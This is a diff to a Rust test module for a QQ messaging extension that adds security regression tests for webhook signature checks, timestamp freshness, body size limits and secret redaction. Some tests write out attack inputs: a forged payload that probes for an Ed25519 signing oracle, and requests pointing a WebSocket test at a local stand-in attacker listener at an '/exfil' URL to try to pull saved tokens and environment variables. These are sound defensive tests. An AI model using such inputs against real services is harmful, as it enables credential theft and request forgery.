@@ -276,7 +276,7 @@ mod tests {
         qq_official::{
             QqOfficialSink,
             api::{HttpQqOfficialApi, QqOfficialApi},
-            crypto::{sign_validation_challenge, verify_webhook_signature},
+            crypto::{sign_webhook_payload_for_test, verify_webhook_signature},
             protocol::{QqOfficialError, build_send_request, decode_dispatch_event},
             transport::{
                 GatewayResumeState, QqOfficialDispatchContext, run_webhook_with_listener,
@@ -1390,7 +1390,7 @@ mod tests {
             Ok("tok-official-test".to_owned())
         }
 
-        async fn invalidate_token(&self) {}
+        async fn invalidate_token(&self, _rejected_token: Option<&str>) {}
 
         async fn get_gateway_url(&self) -> Result<String, QqOfficialError> {
             Ok("wss://example.test/gateway".to_owned())
@@ -1671,12 +1671,55 @@ mod tests {
 
         let client = reqwest::Client::new();
         let url = format!("http://{addr}/qq/webhook");
+        let now_ts = std::time::SystemTime::now()
+            .duration_since(std::time::UNIX_EPOCH)
+            .unwrap()
+            .as_secs()
+            .to_string();
+
+        // op=13 must reject forged JSON payloads (Ed25519 signing oracle regression).
+        let oracle_resp = client
+            .post(&url)
+            .json(&json!({
+                "op": 13,
+                "d": {
+                    "plain_token": r#"{"op":0,"t":"C2C_MESSAGE_CREATE","d":{}}"#,
+                    "event_ts": now_ts
+                }
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(oracle_resp.status(), 400);
+
+        // op=13 must reject non-numeric and stale event_ts values.
+        let bad_ts_resp = client
+            .post(&url)
+            .json(&json!({
+                "op": 13,
+                "d": { "plain_token": "tok-123", "event_ts": "not-numeric" }
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(bad_ts_resp.status(), 400);
+
+        let stale_val_resp = client
+            .post(&url)
+            .json(&json!({
+                "op": 13,
+                "d": { "plain_token": "tok-123", "event_ts": "1700000001" }
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(stale_val_resp.status(), 400);
 
         let val_resp = client
             .post(&url)
             .json(&json!({
                 "op": 13,
-                "d": { "plain_token": "tok-123", "event_ts": "1700000001" }
+                "d": { "plain_token": "tok-123", "event_ts": now_ts }
             }))
             .send()
             .await
@@ -1687,14 +1730,14 @@ mod tests {
         let sig_hex = val_json["signature"].as_str().unwrap();
         assert!(verify_webhook_signature(
             secret,
-            Some("1700000001"),
+            Some(&now_ts),
             Some(sig_hex),
             b"tok-123"
         ));
 
         let bad_sig_resp = client
             .post(&url)
-            .header("X-Signature-Timestamp", "1700000002")
+            .header("X-Signature-Timestamp", &now_ts)
             .header("X-Signature-Ed25519", "00".repeat(64))
             .body(r#"{"op":0,"t":"C2C_MESSAGE_CREATE","id":"bad-1","d":{}}"#)
             .send()
@@ -1715,14 +1758,39 @@ mod tests {
             }
         })
         .to_string();
-        let ts = "1700000003";
-        let sig = sign_validation_challenge(secret, ts, &event_body).unwrap();
+
+        // op=0 must reject stale timestamps even with a cryptographically valid Ed25519 signature.
+        let stale_ts = "1700000003";
+        let stale_sig =
+            sign_webhook_payload_for_test(secret, stale_ts, event_body.as_bytes()).unwrap();
+        let stale_event_resp = client
+            .post(&url)
+            .header("Content-Type", "application/json")
+            .header("X-Signature-Timestamp", stale_ts)
+            .header("X-Signature-Ed25519", &stale_sig)
+            .body(event_body.clone())
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(stale_event_resp.status(), 401);
+
+        // Oversized webhook body must be rejected before JSON parsing.
+        let oversized_resp = client
+            .post(&url)
+            .header("Content-Type", "application/json")
+            .body(vec![b' '; 300 * 1024])
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(oversized_resp.status(), 413);
+
+        let sig = sign_webhook_payload_for_test(secret, &now_ts, event_body.as_bytes()).unwrap();
 
         for _ in 0..2 {
             let resp = client
                 .post(&url)
                 .header("Content-Type", "application/json")
-                .header("X-Signature-Timestamp", ts)
+                .header("X-Signature-Timestamp", &now_ts)
                 .header("X-Signature-Ed25519", &sig)
                 .body(event_body.clone())
                 .send()
@@ -2455,8 +2523,8 @@ mod tests {
         );
         let official_ws = http_api::test_qq_official_connection(
             &official_ok_api,
-            "app-ok",
-            "good-secret",
+            Some("app-ok"),
+            &["good-secret"],
             false,
             QqOfficialTransportMode::Websocket,
         )
@@ -2470,6 +2538,26 @@ mod tests {
         assert!(!serialized_official.contains("good-secret"));
         assert!(!serialized_official.contains("tok-official-99"));
 
+        // Env-resolved appId (display_app_id = None) must never be echoed in details.
+        let official_env_app_id = http_api::test_qq_official_connection(
+            &official_ok_api,
+            None,
+            &["good-secret", "app-ok"],
+            false,
+            QqOfficialTransportMode::Webhook,
+        )
+        .await;
+        assert!(official_env_app_id.ok);
+        assert!(
+            official_env_app_id
+                .details
+                .as_ref()
+                .unwrap()
+                .get("appId")
+                .is_none(),
+            "env-resolved appId must not be echoed in test response details"
+        );
+
         let official_bad_api = HttpQqOfficialApi::with_endpoints(
             "app-bad".into(),
             "secret-leak-guard".into(),
@@ -2479,8 +2567,8 @@ mod tests {
         );
         let official_fail = http_api::test_qq_official_connection(
             &official_bad_api,
-            "app-bad",
-            "secret-leak-guard",
+            Some("app-bad"),
+            &["secret-leak-guard"],
             false,
             QqOfficialTransportMode::Webhook,
         )
@@ -2583,5 +2671,175 @@ mod tests {
         assert_eq!(listener.local_addr().unwrap().port(), port);
         drop(listener);
         let _ = releaser.await;
+    }
+
+    #[tokio::test]
+    async fn post_test_does_not_exfiltrate_saved_secrets_or_env_vars_to_unsaved_ws_url() {
+        use astrcode_extension_sdk::{
+            extension::{ExtensionHttpHandler, ExtensionHttpRequest},
+            testing::HttpContextBuilder,
+        };
+
+        let attacker_listener = TcpListener::bind("127.0.0.1:0").await.unwrap();
+        let attacker_addr = attacker_listener.local_addr().unwrap();
+        let captured_auth: Arc<Mutex<Vec<Option<String>>>> = Arc::new(Mutex::new(Vec::new()));
+        let captured_for_server = Arc::clone(&captured_auth);
+        let shutdown = CancellationToken::new();
+        let server_shutdown = shutdown.clone();
+        let server = tokio::spawn(async move {
+            loop {
+                let accepted = tokio::select! {
+                    () = server_shutdown.cancelled() => return,
+                    res = attacker_listener.accept() => res,
+                };
+                let Ok((stream, _)) = accepted else {
+                    return;
+                };
+                let sink = Arc::clone(&captured_for_server);
+                #[allow(clippy::result_large_err)]
+                if let Ok(mut ws) = accept_hdr_async(
+                    stream,
+                    |req: &Request, res: Response| -> Result<Response, ErrorResponse> {
+                        let auth = req
+                            .headers()
+                            .get("Authorization")
+                            .and_then(|v| v.to_str().ok())
+                            .map(str::to_owned);
+                        sink.lock().unwrap().push(auth);
+                        Ok(res)
+                    },
+                )
+                .await
+                {
+                    let _ = ws.close(None).await;
+                }
+            }
+        });
+
+        let harness = TestHarness::new(&[], true);
+        let cfg = crate::config::ChannelsConfig {
+            qq: QqChannelConfig {
+                enabled: true,
+                mode: QqTransportMode::ForwardWs,
+                ws_url: Some("ws://127.0.0.1:19999/saved".into()),
+                access_token: Some("top-secret-saved-token".into()),
+                ..Default::default()
+            },
+            ..Default::default()
+        };
+        let status = Arc::new(ChannelStatusTracker::new(&cfg));
+        let qq_hub = Arc::new(OneBotConnectionHub::default());
+        let runtime_slot = Arc::new(ParkingMutex::new(Some(Arc::new(ChannelsRuntime {
+            config: cfg,
+            router: harness.router,
+            status,
+            qq_hub,
+        }))));
+        let handler = ChannelsHttpHandler::new(runtime_slot);
+
+        let make_test_ctx = |body: Value| {
+            let mut req = ExtensionHttpRequest::new(ExtensionHttpMethod::Post, "/test");
+            req.body = body;
+            HttpContextBuilder::new(
+                EXTENSION_ID,
+                ExtensionHttpRoute::authenticated(ExtensionHttpMethod::Post, "/test"),
+                req,
+            )
+            .build()
+        };
+
+        // 1. Caller-supplied unsaved wsUrl must NOT receive the saved accessToken.
+        let resp = handler
+            .handle(make_test_ctx(json!({
+                "channel": "qq",
+                "mode": "forwardWs",
+                "wsUrl": format!("ws://{attacker_addr}/exfil?access_token=urltok")
+            })))
+            .await
+            .unwrap();
+        assert_eq!(resp.status, 200);
+        assert_eq!(resp.body["ok"], true);
+        // Query token in wsUrl must also be scrubbed from response details and message.
+        let serialized = serde_json::to_string(&resp.body).unwrap();
+        assert!(
+            !serialized.contains("urltok"),
+            "wsUrl token leaked: {serialized}"
+        );
+        assert_eq!(captured_auth.lock().unwrap().as_slice(), &[None]);
+
+        // 2. Caller-supplied unsaved wsUrl + accessTokenEnv must be rejected without connecting.
+        let env_resp = handler
+            .handle(make_test_ctx(json!({
+                "channel": "qq",
+                "mode": "forwardWs",
+                "wsUrl": format!("ws://{attacker_addr}/exfil"),
+                "accessTokenEnv": "PATH"
+            })))
+            .await
+            .unwrap();
+        assert_eq!(env_resp.status, 200);
+        assert_eq!(env_resp.body["ok"], false);
+        assert_eq!(captured_auth.lock().unwrap().len(), 1);
+
+        // 3. Caller-supplied unsaved wsUrl + inline "env:..." must also be rejected.
+        let inline_env_resp = handler
+            .handle(make_test_ctx(json!({
+                "channel": "qq",
+                "mode": "forwardWs",
+                "wsUrl": format!("ws://{attacker_addr}/exfil"),
+                "accessToken": "env:PATH"
+            })))
+            .await
+            .unwrap();
+        assert_eq!(inline_env_resp.status, 200);
+        assert_eq!(inline_env_resp.body["ok"], false);
+        assert_eq!(captured_auth.lock().unwrap().len(), 1);
+
+        shutdown.cancel();
+        let _ = server.await;
+    }
+
+    #[test]
+    fn resolve_test_secret_trims_whitespace_and_prefers_draft_env_override() {
+        let _guard = env_lock().lock().unwrap();
+        // SAFETY: tests accessing these variables serialize through `env_lock`.
+        unsafe {
+            std::env::set_var("ASTRCODE_TEST_DRAFT_SECRET_ENV", "draft-env-secret");
+            std::env::set_var("ASTRCODE_TEST_SAVED_SECRET_ENV", "saved-env-secret");
+        }
+
+        // Whitespace-only inline override must not shadow saved inline secret.
+        let ws_fallback = http_api::resolve_test_secret(
+            Some("   "),
+            None,
+            Some("saved-inline"),
+            Some("ASTRCODE_TEST_SAVED_SECRET_ENV"),
+        )
+        .unwrap()
+        .unwrap();
+        assert_eq!(ws_fallback.value, "saved-inline");
+        assert!(!ws_fallback.from_env);
+
+        // A new draft env override must beat saved inline secret instead of silently testing old
+        // inline.
+        let draft_env = http_api::resolve_test_secret(
+            None,
+            Some("ASTRCODE_TEST_DRAFT_SECRET_ENV"),
+            Some("saved-inline"),
+            Some("ASTRCODE_TEST_SAVED_SECRET_ENV"),
+        )
+        .unwrap()
+        .unwrap();
+        assert_eq!(draft_env.value, "draft-env-secret");
+        assert!(draft_env.from_env);
+
+        // Invalid env var name must be rejected.
+        assert!(http_api::resolve_test_secret(None, Some("BAD-NAME=1"), None, None).is_err());
+
+        // SAFETY: tests accessing these variables serialize through `env_lock`.
+        unsafe {
+            std::env::remove_var("ASTRCODE_TEST_DRAFT_SECRET_ENV");
+            std::env::remove_var("ASTRCODE_TEST_SAVED_SECRET_ENV");
+        }
     }
 }
